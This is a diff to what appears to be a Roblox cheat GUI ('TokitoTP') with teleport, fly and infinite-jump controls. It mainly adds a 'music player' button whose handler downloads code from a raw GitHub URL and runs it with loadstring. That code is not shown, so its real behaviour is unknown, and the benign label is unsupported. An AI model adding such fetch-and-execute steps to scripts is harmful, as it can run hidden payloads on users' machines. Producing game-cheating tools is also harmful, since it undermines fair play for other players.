@@ -196,7 +196,7 @@ gui.Parent = game.CoreGui
 
 local main = Instance.new("Frame")
 main.Parent = gui
-main.Size = UDim2.new(0, 255, 0, 250)
+main.Size = UDim2.new(0, 255, 0, 282)
 main.Position = UDim2.new(0.35, 0, 0.25, 0)
 main.BackgroundColor3 = Color3.fromRGB(15, 17, 26)
 main.BorderSizePixel = 0
@@ -448,13 +448,29 @@ flyButton.TextColor3 = Color3.fromRGB(255, 255, 255)
 Instance.new("UICorner", flyButton).CornerRadius = UDim.new(0, 10)
 
 --==================================================
+-- REPRODUCTOR DE MUSICA
+--==================================================
+
+local musicButton = Instance.new("TextButton")
+musicButton.Parent = main
+musicButton.Size = UDim2.new(1, -20, 0, 28)
+musicButton.Position = UDim2.new(0, 10, 0, 250)
+musicButton.BackgroundColor3 = Color3.fromRGB(33, 38, 55)
+musicButton.Text = "Reproductor de musica"
+musicButton.Font = Enum.Font.GothamBold
+musicButton.TextSize = 12
+musicButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+
+Instance.new("UICorner", musicButton).CornerRadius = UDim.new(0, 10)
+
+--==================================================
 -- PLAYER LIST
 --==================================================
 
 local list = Instance.new("ScrollingFrame")
 list.Parent = main
 list.Size = UDim2.new(1, -20, 0, 0)
-list.Position = UDim2.new(0, 10, 0, 254)
+list.Position = UDim2.new(0, 10, 0, 286)
 list.BackgroundTransparency = 1
 list.BorderSizePixel = 0
 list.ScrollBarThickness = 4
@@ -1079,6 +1095,41 @@ flyButton.MouseButton1Click:Connect(function()
 end)
 
 --==================================================
+-- REPRODUCTOR DE MUSICA
+--==================================================
+
+local musicLoading = false
+
+musicButton.MouseButton1Click:Connect(function()
+	if musicLoading then
+		return
+	end
+
+	musicLoading = true
+	musicButton.Text = "Cargando reproductor..."
+
+	task.spawn(function()
+		local ok, err = pcall(function()
+			local code = game:HttpGet("https://raw.githubusercontent.com/mariandrespat18-cpu/Vrg/refs/heads/main/iii")
+			local fn, loadErr = loadstring(code)
+			assert(fn, loadErr)
+			fn()
+		end)
+
+		musicLoading = false
+
+		if musicButton.Parent then
+			if ok then
+				musicButton.Text = "Reproductor de musica"
+			else
+				musicButton.Text = "Error al cargar (tocar de nuevo)"
+				warn("[TokitoTP] No se pudo abrir el reproductor de musica:", err)
+			end
+		end
+	end)
+end)
+
+--==================================================
 -- GUI SIZE
 --==================================================
 
@@ -1098,12 +1149,13 @@ local function updateSize()
 		holdJumpButton.Visible = false
 		infiniteJumpButton.Visible = false
 		flyButton.Visible = false
+		musicButton.Visible = false
 		list.Visible = false
 		toggleList.Visible = false
 		minimize.Text = "+"
 
 	elseif listOpen then
-		main:TweenSize(UDim2.new(0, 255, 0, 434), Enum.EasingDirection.Out, Enum.EasingStyle.Quad, 0.18, true)
+		main:TweenSize(UDim2.new(0, 255, 0, 466), Enum.EasingDirection.Out, Enum.EasingStyle.Quad, 0.18, true)
 
 		selectedLabel.Visible = true
 		tpButton.Visible = true
@@ -1117,16 +1169,17 @@ local function updateSize()
 		holdJumpButton.Visible = true
 		infiniteJumpButton.Visible = true
 		flyButton.Visible = true
+		musicButton.Visible = true
 
 		list.Visible = true
-		list.Position = UDim2.new(0, 10, 0, 254)
+		list.Position = UDim2.new(0, 10, 0, 286)
 		list:TweenSize(UDim2.new(1, -20, 0, 165), Enum.EasingDirection.Out, Enum.EasingStyle.Quad, 0.18, true)
 
 		toggleList.Visible = true
 		minimize.Text = "-"
 
 	else
-		main:TweenSize(UDim2.new(0, 255, 0, 250), Enum.EasingDirection.Out, Enum.EasingStyle.Quad, 0.18, true)
+		main:TweenSize(UDim2.new(0, 255, 0, 282), Enum.EasingDirection.Out, Enum.EasingStyle.Quad, 0.18, true)
 
 		selectedLabel.Visible = true
 		tpButton.Visible = true
@@ -1140,6 +1193,7 @@ local function updateSize()
 		holdJumpButton.Visible = true
 		infiniteJumpButton.Visible = true
 		flyButton.Visible = true
+		musicButton.Visible = true
 		list.Visible = false
 		toggleList.Visible = true
 		minimize.Text = "-"
